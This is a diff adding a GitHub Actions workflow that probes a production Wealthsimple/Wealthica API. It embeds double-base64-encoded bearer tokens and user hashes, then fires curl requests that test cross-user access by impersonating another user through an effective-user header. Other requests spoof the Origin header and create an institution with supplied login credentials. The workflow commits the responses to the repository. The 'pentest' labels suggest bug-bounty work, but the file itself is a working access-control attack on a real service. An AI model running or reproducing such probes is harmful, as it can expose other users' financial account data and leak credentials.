@@ -1,0 +1,39 @@
+name: probe
+on: push
+permissions:
+  contents: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: battery
+        run: |
+          T1=$(printf '%s' 'ZXlKcmFXUWlPaUp1U1hBMFQydEZZV2hMYVVvd05raGFlRFEyTTJwcFlUVXpUWGRYTkZrdmVXdFplSHBQTjI1RVozWk5QU0lzSW1Gc1p5STZJbEpUTWpVMkluMC5leUp6ZFdJaU9pSmpZelprT1RWbU9DMDFNR0l4TFRjd016UXRPVGs1TkMwNU16STBOR015TURZMU1qUWlMQ0psYldGcGJGOTJaWEpwWm1sbFpDSTZkSEoxWlN3aVlXMXlJanBiSW5CM1pDSmRMQ0pwYzNNaU9pSm9kSFJ3Y3pvdkwyTnZaMjVwZEc4dGFXUndMbU5oTFdObGJuUnlZV3d0TVM1aGJXRjZiMjVoZDNNdVkyOXRMMk5oTFdObGJuUnlZV3d0TVY5SFNtYzVPRE5sWVd3aUxDSmpiMmR1YVhSdk9uVnpaWEp1WVcxbElqb2lkM053Y205a2RXTjBhVzl1TFdSaFlUVTFNMll6TXpJME9HWTVOVE13TVdSbU0yTTBZMk5oWVRrNE1qZzVRR0Z3Y0M1M1pXRnNkR2hwWTJFaUxDSnZjbWxuYVc1ZmFuUnBJam9pTTJSak9ESmlOV1V0T1RFd1pTMDBNamt3TFdJMlpEQXROemN6WTJSa1pXWTNOMlF6SWl3aVlYVmtJam9pTTJjNFpYVnRhbW94YkRZM2RXRnNjVFJqT0RCMmJHWnpZbXNpTENKaFkzSWlPaUoxY200NlkyOW5ibWwwYnpwc2IyRTZNU0lzSW1WMlpXNTBYMmxrSWpvaVlUQTJNVEEwWlRVdFpUaG1aQzAwTm1FNExXSmxNemN0TTJReU16TTRPREZrTm1RMklpd2lkRzlyWlc1ZmRYTmxJam9pYVdRaUxDSmhkWFJvWDNScGJXVWlPakUzT1RZeU56azFOeklzSW01aGJXVWlPaUpwWkdWdWRHbDBlUzFYTjJsMFFtaHBOVmM1YVRCc2VHNXVXV1Z4YlZoUFFXSlZNemdpTENKbGVIQWlPakUzT1RZeU9EQXhOeklzSW1saGRDSTZNVGM1TmpJM09UVTNNaXdpYW5ScElqb2lZVEZsWVRVMFlXTXRaVGN6WVMwME4yWTNMVGswTWpndE5XTmpZbUptWVdabVpHVmtJaXdpWlcxaGFXd2lPaUozYzNCeWIyUjFZM1JwYjI0dFpHRmhOVFV6WmpNek1qUTRaamsxTXpBeFpHWXpZelJqWTJGaE9UZ3lPRGxBWVhCd0xuZGxZV3gwYUdsallTSjkueXJ4R052ZXV1LXBTQXhDNDBqaDZXMDhwR0VFOHZtWFMzMDJIUDNxOUlNallrZS1fMnRaaXVYZDdNYTVOMGF2TVdhMmI5MnREWEFJS21KczJzX0hiWjBGem02RGRDX1BPOHhuRmZhbUJpN1VCVEJfWG0xcVFsU0ZCb1dzdGJYS2d1d0Nxb0lrU2EwY0Z1NE0wMmJaUWNYV1BqZ3VFbzdKQ195U0xyN05UTDhPalNfcUtEZlpPSHo2S1RMbEYzRXVZRnNYbDV6aEt1WjF5RFZvV2QzdE1RMmV6RWtvMHZXbmE5RjE5SzJvOTVhOWMyOE1uazZRTkhXUzBUbDdYRzR5OGdCY1NCWUhLMWs1VGNabWRMLWtHMDFydDN5OW5iUGstNy0wNmc2dlFkSUVDOTlGRHNvVGxEV243RkU0TUpVNFpwWWU4d3k4amFqbDZVRWNIUmRyWWZB' | base64 -d)
+          T2=$(printf '%s' 'ZXlKcmFXUWlPaUp1U1hBMFQydEZZV2hMYVVvd05raGFlRFEyTTJwcFlUVXpUWGRYTkZrdmVXdFplSHBQTjI1RVozWk5QU0lzSW1Gc1p5STZJbEpUTWpVMkluMC5leUp6ZFdJaU9pSTNZelJrTXpWbE9DMWhNRE14TFRjd05HSXRPR1ZpWkMwM056Z3dOVGMwT0RSaU1UVWlMQ0psYldGcGJGOTJaWEpwWm1sbFpDSTZkSEoxWlN3aVlXMXlJanBiSW5CM1pDSmRMQ0pwYzNNaU9pSm9kSFJ3Y3pvdkwyTnZaMjVwZEc4dGFXUndMbU5oTFdObGJuUnlZV3d0TVM1aGJXRjZiMjVoZDNNdVkyOXRMMk5oTFdObGJuUnlZV3d0TVY5SFNtYzVPRE5sWVd3aUxDSmpiMmR1YVhSdk9uVnpaWEp1WVcxbElqb2lkM053Y205a2RXTjBhVzl1TFdKak1UWXlabUkxWmpaaE16QmxNREExT0RKaFpEQmhOMll6TXpoa1lqTmxRR0Z3Y0M1M1pXRnNkR2hwWTJFaUxDSnZjbWxuYVc1ZmFuUnBJam9pTXpVMFltVXdNVGN0Tm1ZeVlpMDBZbUprTFdJMU0yTXROekU0TkRBM1pXWmxaR05pSWl3aVlYVmtJam9pTTJjNFpYVnRhbW94YkRZM2RXRnNjVFJqT0RCMmJHWnpZbXNpTENKaFkzSWlPaUoxY200NlkyOW5ibWwwYnpwc2IyRTZNU0lzSW1WMlpXNTBYMmxrSWpvaU5HWTFOMlF4TWpZdE1HUTFPUzAwTVdRd0xUazVPVEV0WWpFeE5qQTRaREJrTkRjMElpd2lkRzlyWlc1ZmRYTmxJam9pYVdRaUxDSmhkWFJvWDNScGJXVWlPakUzT1RZeU56azFOek1zSW01aGJXVWlPaUpwWkdWdWRHbDBlUzFKYW5SeVNIVk9iSGhzZG5KVlVFaEdPVGxaUlVwdWNWaHlURFFpTENKbGVIQWlPakUzT1RZeU9EQXhOek1zSW1saGRDSTZNVGM1TmpJM09UVTNNeXdpYW5ScElqb2lNV1ptWVRCaVkyVXROR0l3WWkwME1qVXhMVGxoWWprdE56UTFNemMxWkRWaFlqUTBJaXdpWlcxaGFXd2lPaUozYzNCeWIyUjFZM1JwYjI0dFltTXhOakptWWpWbU5tRXpNR1V3TURVNE1tRmtNR0UzWmpNek9HUmlNMlZBWVhCd0xuZGxZV3gwYUdsallTSjkuWGQ3UFVHTjdYcmdnMzFpdlJ4TXdlM3QwYVh5MldCOXhJVThKMXBXc29uWllETmlzZEk0cVBnbUx1LUt5VGJRYXFOUDJXM2pLUlNxTFQ3bE0xOWxBZ29UQU5VbElmRUk1azRVNkdQOUpTQ19Kb1huMlZpdG9idnRuNjd1eEUyUzN3SVhVNkxVYmUyQzM4a3lKSHlHYWV1b0Z4ZGYwakRldktacVVsQlR0OWZqOEw2aUhSLVp0b3JNSmJxRTBqWVRrdnlSYnlCdVprcTlhb2N3dGZMZnFCUHJUWnRPTHY4Nk9UMEdRcERZV3hHNlRRN2N0OGM2Tm9kOHRUcS0tV0RLZXAzZVNCZmxKNm5LanA5dU1peGxvV1otcVdlamdPX0g5N1NMUGlEamZlVmRUNTV4U1k4emg5bXZaWmFGNUhKOGNmY1J5US1qNUhaWUJSbGtzYU5TOExB' | base64 -d)
+          H1='daa553f33248f95301df3c4ccaa98289'
+          H2='bc162fb5f6a30e00582ad0a7f338db3e'
+          API='https://wst-api.wealthsimple.com'
+          {
+          echo "=== A providers (t1)"; curl -sS -m 20 -o /tmp/a -w 'HTTP %{http_code}
+' $API/api/providers -H "Authorization: Bearer $T1"; head -c 200 /tmp/a; echo
+          echo "=== B institutions (t1)"; curl -sS -m 20 -o /tmp/b -w 'HTTP %{http_code}
+' $API/api/institutions -H "Authorization: Bearer $T1"; head -c 200 /tmp/b; echo
+          echo "=== C institutions effown (t1+H1)"; curl -sS -m 20 -o /tmp/c -w 'HTTP %{http_code}
+' $API/api/institutions -H "Authorization: Bearer $T1" -H "X-Wealthica-Effective-User: $H1"; head -c 200 /tmp/c; echo
+          echo "=== D institutions origin (t1)"; curl -sS -m 20 -o /tmp/d -w 'HTTP %{http_code}
+' $API/api/institutions -H "Authorization: Bearer $T1" -H "Origin: https://wst-connect.wealthsimple.com" -H "Referer: https://wst-connect.wealthsimple.com/"; head -c 200 /tmp/d; echo
+          echo "=== E track (t1)"; curl -sS -m 20 -o /tmp/e -w 'HTTP %{http_code}
+' -X POST $API/api/track/wealthica-connect -H "Authorization: Bearer $T1" -H 'Content-Type: application/json' -d '{"eventName":"view_wst_connect","flow":"pentest"}'; head -c 200 /tmp/e; echo
+          echo "=== F institutions (t2 cross H1)"; curl -sS -m 20 -o /tmp/f -w 'HTTP %{http_code}
+' $API/api/institutions -H "Authorization: Bearer $T2" -H "X-Wealthica-Effective-User: $H1"; head -c 200 /tmp/f; echo
+          echo "=== G create (t1)"; curl -sS -m 20 -o /tmp/g -w 'HTTP %{http_code}
+' -X POST $API/api/institutions -H "Authorization: Bearer $T1" -H "X-Wealthica-Effective-User: $H1" -H 'Content-Type: application/json' -d '{"name":"AGF","type":"agf","credentials":{"username":"wsbounty@invalid.test","password":"PlzSync1!x"},"flow":"money_management","source":"wealthica connect","flowId":"pentest-flow","platform":"web"}'; head -c 600 /tmp/g; echo
+          } > results.txt 2>&1
+      - name: commit
+        run: |
+          git config user.name "probe-bot"
+          git config user.email "probe-bot@users.noreply.github.com"
+          git add results.txt || true
+          git commit -m "probe results" || true
+          git push
